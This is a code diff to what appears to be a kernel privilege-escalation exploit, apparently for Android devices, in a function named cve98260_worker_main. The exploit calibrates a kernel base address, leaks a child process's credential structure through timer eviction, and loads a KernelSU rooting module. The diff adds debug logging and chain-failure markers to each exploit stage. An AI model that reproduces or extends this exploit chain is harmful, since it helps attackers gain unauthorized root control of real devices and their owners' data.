@@ -3478,11 +3478,15 @@ static int cve98260_worker_main(int argc, char **argv)
         }
     }
     enable_events();
+    logf("[precheck] events enabled\n");
     kick_rss();
+    logf("[precheck] rss kicked\n");
     usleep(50000);
 
+    logf("[base] calibrating\n");
     g_base = calibrate_base(raw, evs);
-    if (!g_base) { logf("[-] base calibration failed\n"); return 1; }
+    if (!g_base) { logf("[-] base calibration failed\n"); logf("KSU_CHAIN_FAIL\n"); return 1; }
+    logf("[base] calibrated base=%#llx\n", g_base);
 
     ksu_mode = getenv("CVE_KSU_MODE");
     int a55_ksu = ksu_mode && !strcmp(ksu_mode, "1") &&
@@ -3492,9 +3496,11 @@ static int cve98260_worker_main(int argc, char **argv)
     struct evict ev;
 
     memset(&ev, 0, sizeof(ev));
+    logf("[main] ksu_mode=%s a55_ksu=%d\n", ksu_mode ? ksu_mode : "(null)", a55_ksu);
     if (a55_ksu)
         calibrate_cred_site(raw, evs);
     prefill_timers(PREFILL_TIMERS);
+    logf("[main] timers prefilled\n");
 
     pid_t C = -1;
     int go_fd = -1, st_fd = -1;
@@ -3532,17 +3538,23 @@ static int cve98260_worker_main(int argc, char **argv)
                 return 1;
             }
             ksu_prepared = 1;
+            logf("[ksu] module prepared before evict\n");
         }
+        logf("[main] evict_start\n");
         if (evict_start(&ev, shell_mode))
-            return 1;
+            { logf("[-] evict_start failed\n"); logf("KSU_CHAIN_FAIL\n"); return 1; }
+        logf("[main] evict_stall\n");
         if (evict_stall(&ev)) {
             evict_abort(&ev);
+            logf("[-] evict_stall failed\n"); logf("KSU_CHAIN_FAIL\n");
             return 1;
         }
+        logf("[main] evict_leak\n");
         R = evict_leak(&ev, raw, evs);
         if (!R) {
             logf("[-] evict: no bprm cred captured\n");
             evict_abort(&ev);
+            logf("KSU_CHAIN_FAIL\n");
             return 1;
         }
         C = ev.pid;
@@ -3552,7 +3564,7 @@ static int cve98260_worker_main(int argc, char **argv)
     } else {
         R = leak_cred(raw, evs, &C, &go_fd, &st_fd, shell_mode);
     }
-    if (!R) { logf("[-] cred leak failed\n"); return 1; }
+    if (!R) { logf("[-] cred leak failed\n"); logf("KSU_CHAIN_FAIL\n"); return 1; }
     logf("[+] child=%d cred=%#llx\n", C, R);
     if (leak_only) {
         if (a55_evict) {
@@ -3602,10 +3614,12 @@ static int cve98260_worker_main(int argc, char **argv)
         }
 
         if (!ksu_prepared) {
+            logf("[ksu] materializing module (late path)\n");
             if (ksu_materialize_98260() != 0) {
                 logf("[-] ksu materialize failed\n");
                 if (g_held)
                     park_forever("ksu materialize failed; held zombies");
+                logf("KSU_CHAIN_FAIL\n");
                 return 1;
             }
         }
